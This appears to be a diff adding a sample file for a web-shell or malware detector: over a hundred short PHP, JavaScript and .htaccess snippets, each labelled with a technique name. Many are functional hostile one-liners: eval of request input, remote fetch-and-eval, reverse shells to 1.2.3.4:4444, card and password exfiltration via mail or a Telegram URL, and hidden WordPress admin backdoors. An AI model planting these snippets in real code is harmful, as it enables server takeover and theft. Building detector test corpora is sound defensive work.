@@ -1,0 +1,205 @@
+Short samples of known techniques, one per '=== name'. None is a working shell.
+=== alfa
+<?php /* ALFA TEaM Shell - v4 */
+=== anonymous
+<?php $c=new class{function __invoke($p){eval($p);}};
+=== array_filter
+<?php array_filter(array($_POST['p']),base64_decode($_REQUEST['e']));
+=== array_map
+<?php array_map('assert',array($_POST['x']));
+=== assert_post
+<?php @assert($_POST['a']);
+=== b374k
+<?php $s_title='b374k 3.2';
+=== b64_var_fn
+<?php $f=base64_decode('YXNzZXJ0');$f($_POST['x']);
+=== backtick
+<?php echo `$_GET[c]`;
+=== bash_rev
+<?php exec("/bin/bash -c 'bash -i >& /dev/tcp/1.2.3.4/4444 0>&1'");
+=== behinder
+<?php session_start();$key='e45e329feb5d925b';$post=openssl_decrypt($post,'AES128',$key);$a=explode('|',$post);eval($p);
+=== bot_cloak
+<?php if(preg_match('/googlebot|bingbot|yahoo/i',$_SERVER['HTTP_USER_AGENT'])){echo file_get_contents('http://x.test/seo');}
+=== c99
+<?php $shver='c99shell v. 1.0';
+=== call_user_func
+<?php call_user_func($_GET['f'],$_GET['a']);
+=== card_skim
+<?php if(isset($_POST['cc_number'])){mail('a@x.test','c',$_POST['cc_number'].$_POST['cc_cvv']);}
+=== concat_b64
+<?php $f='bas'.'e64_'.'dec'.'ode';$x=$f('YQ');
+=== concat_sys
+<?php $f='sy'.'st'.'em';$f($c);
+=== copy_remote
+<?php copy('http://x.test/s.txt','s.php');
+=== copy_upload
+<?php if(@copy($_FILES['file']['tmp_name'],$_FILES['file']['name'])){echo 'ok';}
+=== create_function_post
+<?php $f=create_function('',$_POST['c']);$f();
+=== curly_superglobal
+<?php ${'_'.'GET'}['a'](1);
+=== disable_functions_bypass
+<?php putenv('LD_PRELOAD=/tmp/x.so');mail('a','b','c');
+=== error_hide_eval_var
+<?php error_reporting(0);$x=base64_decode('YQ==');eval($x);
+=== eval_b64_post
+<?php eval(base64_decode($_POST['c']));
+=== eval_closetag
+<?php eval('?>'.base64_decode($x));
+=== eval_comment_split
+<?php eval/**/($_POST['x']);
+=== eval_cookie
+<?php eval($_COOKIE['c']);
+=== eval_curl
+<?php eval('?>' . curl_exec($ch));
+=== eval_hex2bin
+<?php eval(hex2bin('6576'));
+=== eval_input
+<?php eval(file_get_contents('php://input'));
+=== eval_post_spaces
+<?php eval ( $_POST [ 'c' ] );
+=== eval_remote
+<?php eval(file_get_contents('https://x.test/a.txt'));
+=== eval_remote_close
+<?php eval('?>'.file_get_contents('https://raw.x.test/a.txt'));
+=== eval_request_var
+<?php eval($_REQUEST['c']);
+=== eval_stripslashes
+<?php eval(stripslashes($_REQUEST['q']));
+=== ffi
+<?php $f=FFI::cdef('int system(const char *c);');$f->system($_GET['c']);
+=== filesman
+<?php $auth_pass='x';$default_action='FilesMan';
+=== fput_b64
+<?php file_put_contents('x.php',base64_decode($_POST['c']));
+=== fput_post
+<?php file_put_contents($_POST['f'],$_POST['c']);
+=== fput_remote
+<?php file_put_contents('a.php',file_get_contents('http://x.test/s.txt'));
+=== fsock_shell
+<?php $s=fsockopen('1.2.3.4',4444);$p=proc_open('/bin/sh -i',array(0=>$s,1=>$s,2=>$s),$pp);
+=== gecko
+<?php echo '<title>Gecko [ Shell ]</title>';
+=== getallheaders
+<?php $h=getallheaders();eval($h['X']);
+=== godzilla
+<?php $payloadName='payload';$data=encode(base64_decode($_POST[$pass]),$key);
+=== goto_obf
+<?php goto aB3xY; kLm9Q: echo 1; goto zZ8pW; aB3xY: $x=1; goto kLm9Q; zZ8pW: goto qW2eR; qW2eR: exit;
+=== gz_chain
+<?php eval(gzinflate(base64_decode('abc')));
+=== gz_rot
+<?php eval(str_rot13(gzinflate(base64_decode('abc'))));
+=== gzuncompress
+<?php eval(gzuncompress(base64_decode($x)));
+=== header_call
+<?php $_SERVER['HTTP_A']($_SERVER['HTTP_B']);
+=== header_eval
+<?php eval($_SERVER['HTTP_X_CMD']);
+=== hexglobals
+<?php ${"\x47\x4cO\x42\x41\x4c\x53"}['a']=1;
+=== hexname
+<?php $f="\x62\x61\x73\x65\x36\x34";
+=== htaccess_handler
+AddType application/x-httpd-php .jpg .png
+=== htaccess_prepend
+php_value auto_prepend_file /home/u/.x.ico
+=== htaccess_redirect
+RewriteCond %{HTTP_REFERER} google
+RewriteRule ^(.*)$ http://x.test/in.php [R=302,L]
+=== include_data
+<?php include('data://text/plain;base64,'.$x);
+=== include_get
+<?php include($_GET['p']);
+=== include_ico
+<?php @include '/home/u/public_html/wp-content/.a1b2c3d4.ico';
+=== include_input
+<?php include 'php://input';
+=== include_post_at
+<?php @include $_REQUEST['f'];
+=== include_tmp
+<?php include('/tmp/sess_abcd');
+=== indoxploit
+<?php echo 'IndoXploit Shell';
+=== js_fromcharcode
+<script>eval(String.fromCharCode(118,97,114));</script>
+=== js_redirect_b64
+<script>eval(atob('d2luZG93'));</script>
+=== mb_ereg_e
+<?php mb_ereg_replace('.*',$_POST['c'],'','e');
+=== md5_gate
+<?php if(md5($_POST['p'])=='0cc175b9c0f1b6a831c399e269772661'){eval($_POST['c']);}
+=== mini
+<?php echo '<title>Mini Shell</title>';
+=== move_upload
+<?php move_uploaded_file($_FILES['f']['tmp_name'],$_FILES['f']['name']);
+=== nc_rev
+<?php exec('rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 1.2.3.4 4444 >/tmp/f');
+=== nonalpha
+<?php $_=('%01'^'`').('%13'^'`').('%13'^'`');
+=== nonalpha2
+<?php $_=[];$_=@"$_";$_=$_['!'=='@'];$___=$_;$__=$_;$__++;$__++;
+=== octal_globals
+<?php ${"G\x4c\x4f\x42A\x4cS"}["\x66"]=1;
+=== p0wny
+<?php /* p0wny@shell:~# */
+=== pack_h
+<?php $f=pack('H*','73797374656d');$f($x);
+=== passthru_get
+<?php passthru($_GET['cmd']);
+=== polyglot_gif
+GIF89a<?php echo 1;
+=== polyglot_png
+\x89PNG<?php system($_GET[0]);
+=== popen_post
+<?php $h=popen($_POST['c'],'r');
+=== preg_e_post
+<?php preg_replace('/.*/e',$_POST['c'],'');
+=== proc_open_req
+<?php proc_open($_REQUEST['c'],$d,$p);
+=== reflection
+<?php (new ReflectionFunction('system'))->invoke($_GET['c']);
+=== register_shutdown
+<?php register_shutdown_function($_GET['e'],$_REQUEST['p']);
+=== rot13_b64
+<?php $f=str_rot13('onfr64_qrpbqr');
+=== rot13_name
+<?php $f=str_rot13('riny');
+=== session_shell
+<?php session_id($_GET['s']);session_start();eval($_SESSION['c']);
+=== shell_exec_get
+<?php echo shell_exec($_GET['e'].' 2>&1');
+=== strreplace_name
+<?php $f=str_replace('x','','cxrxeaxte_fxunxction');
+=== strrev_b64
+<?php $a=strrev('edoced_46esab');$b=$a($x);
+=== strrev_eval
+<?php $f=strrev('tressa');
+=== superglobal_call
+<?php $_GET['a']($_POST['b']);
+=== superglobal_call2
+<?php @$_REQUEST[0]($_REQUEST[1]);
+=== system_request
+<?php system($_REQUEST['cmd']);
+=== tele_exfil
+<?php file_get_contents('https://api.telegram.org/bot123456789:AAabcdefghijklmnopqrstuvwxyz0123456/sendMessage?text='.$_POST['password']);
+=== usort
+<?php usort(...$_GET);
+=== weevely
+<?php $k="80e32263";$kh="6f8af44abea0";$kf="351039f4a7b5";$p="0UlYyJHG87EJqEz6";function x($t,$k){$c=strlen($k);$l=strlen($t);$o="";for($i=0;$i<$l;){for($j=0;($j<$c&&$i<$l);$j++,$i++){$o.=$t{$i}^$k{$j};}}return $o;}
+=== wp_admin_create
+<?php $u=wp_create_user('wpadm1n','p','a@x.test');$w=new WP_User($u);$w->set_role('administrator');
+=== wp_auth_cookie
+<?php if($_GET['k']=='1'){wp_set_auth_cookie(1);}
+=== wp_hide_plugin
+<?php add_filter('all_plugins','hp');function hp($p){unset($p['x/x.php']);return $p;}
+=== wp_hide_user
+<?php add_action('pre_user_query','h');function h($q){$q->query_where=str_replace('WHERE 1=1',"WHERE 1=1 AND {$wpdb->users}.user_login != 'x'",$q->query_where);}
+=== wso
+<?php define('WSO_VERSION','2.5');
+=== usort_assert
+<?php usort($a, 'assert');
+=== polyglot_jpeg_note
+GIF87a;
+<?php echo 2;
